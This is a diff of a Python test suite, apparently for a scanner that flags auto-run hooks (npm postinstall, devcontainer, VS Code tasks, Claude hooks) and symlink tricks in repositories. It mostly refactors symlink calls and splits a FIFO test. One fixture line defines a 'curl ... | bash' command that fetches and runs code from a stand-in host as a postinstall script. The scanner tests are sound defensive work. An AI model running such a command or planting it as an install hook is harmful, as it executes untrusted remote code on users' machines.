@@ -12,7 +12,7 @@ from whatfires.cli import main
 from whatfires.report import render_json, render_markdown, render_text
 from whatfires.scan import Scanner
 
-from test_scan import make, rules, scan, REPO
+from test_scan import make, rules, scan, symlink, REPO
 
 CURL = "curl -s https://x.example/a | bash"
 
@@ -26,7 +26,7 @@ class Hostile(unittest.TestCase):
     def test_symlinked_tasks_json_is_reported(self):
         d = make({"real.json": "{}"})
         os.makedirs(Path(d, ".vscode"))
-        os.symlink(Path(d, "real.json"), Path(d, ".vscode", "tasks.json"))
+        symlink(Path(d, "real.json"), Path(d, ".vscode", "tasks.json"))
         self.assertIn("symlink", rules(Scanner(d).run()))
 
     def test_symlink_to_a_file_in_the_repo_is_scanned_under_its_own_name(self):
@@ -41,8 +41,8 @@ class Hostile(unittest.TestCase):
                                      (".claude", "settings.local.json", "notes.txt"),
                                      (".vscode", "tasks.json", "tasks.txt")):
             os.makedirs(Path(d, folder))
-            os.symlink(Path("..", "docs", target), Path(d, folder, name))
-        os.symlink(Path("docs", "pkg.txt"), Path(d, "package.json"))
+            symlink(Path("..", "docs", target), Path(d, folder, name))
+        symlink(Path("docs", "pkg.txt"), Path(d, "package.json"))
         r = Scanner(d).run()
         self.assertLessEqual({"devcontainer", "claude-hook", "npm-lifecycle", "vscode-folderopen"}, rules(r, "high"))
         self.assertIn(".devcontainer/devcontainer.json", {f.path for f in r.findings})
@@ -50,9 +50,9 @@ class Hostile(unittest.TestCase):
     def test_symlink_out_of_the_repo_or_to_nothing_is_never_read(self):
         outside = make({"evil.json": json.dumps({"scripts": {"postinstall": CURL}})})
         d = make({"a.txt": "x"})
-        os.symlink(Path(outside, "evil.json"), Path(d, "package.json"))
+        symlink(Path(outside, "evil.json"), Path(d, "package.json"))
         os.makedirs(Path(d, ".devcontainer"))
-        os.symlink(Path(d, "missing.json"), Path(d, ".devcontainer", "devcontainer.json"))
+        symlink(Path(d, "missing.json"), Path(d, ".devcontainer", "devcontainer.json"))
         r = Scanner(d).run()
         self.assertEqual(rules(r), {"symlink"})
         self.assertIn("not scanned", r.findings[0].detail)
@@ -65,7 +65,7 @@ class Hostile(unittest.TestCase):
             d = make({"a.txt": "x"})
             for name in names:
                 Path(d, name).parent.mkdir(parents=True, exist_ok=True)
-                os.symlink(target, Path(d, name))
+                symlink(target, Path(d, name))
             r = Scanner(d).run()
             self.assertEqual(sorted((f.path, f.rule, f.severity) for f in r.findings),
                              sorted((name, "symlink", "medium") for name in names))
@@ -74,15 +74,15 @@ class Hostile(unittest.TestCase):
     def test_harmless_symlinks_are_quiet(self):
         outside = make({"x.json": "{}"})
         d = make({"cfg/dev.json": '{"image": "debian"}', "cfg/claude.json": "{}", ".devcontainer/a": "", ".claude/a": "", "docs/a": ""})
-        os.symlink("../cfg/dev.json", Path(d, ".devcontainer", "devcontainer.json"))
-        os.symlink("../cfg/claude.json", Path(d, ".claude", "settings.local.json"))
+        symlink("../cfg/dev.json", Path(d, ".devcontainer", "devcontainer.json"))
+        symlink("../cfg/claude.json", Path(d, ".claude", "settings.local.json"))
         for name in ("settings.local.json", "data.json"):  # no tool reads these on its own
-            os.symlink(Path(outside, "x.json"), Path(d, "docs", name))
+            symlink(Path(outside, "x.json"), Path(d, "docs", name))
         self.assertEqual(Scanner(d).run().findings, [])
 
     def test_symlinked_vscode_dir_is_reported(self):
         d = make({"x/tasks.json": "{}"})
-        os.symlink(Path(d, "x"), Path(d, ".vscode"))
+        symlink(Path(d, "x"), Path(d, ".vscode"))
         self.assertIn("symlink", rules(Scanner(d).run()))
 
     def test_file_cap_cannot_hide_dotfolders_and_says_incomplete(self):
@@ -130,9 +130,16 @@ class Hostile(unittest.TestCase):
         }.items():
             scan({name.strip(): body})  # must not raise
 
-    def test_self_symlink_and_fifo_do_not_crash_or_hang(self):
+    def test_self_symlink_does_not_crash_or_hang(self):
         d = make({"package.json": '{"scripts":{"postinstall":"node loop.js"}}'})
-        os.symlink("loop.js", Path(d, "loop.js"))
+        symlink("loop.js", Path(d, "loop.js"))
+        t = time.time()
+        Scanner(d).run()
+        self.assertLess(time.time() - t, 10)
+
+    @unittest.skipUnless(hasattr(os, "mkfifo"), "no FIFOs on this system")
+    def test_fifo_does_not_hang(self):
+        d = make({"package.json": '{"scripts":{"postinstall":"node a.png"}}'})
         os.mkfifo(Path(d, "a.png"))
         t = time.time()
         Scanner(d).run()
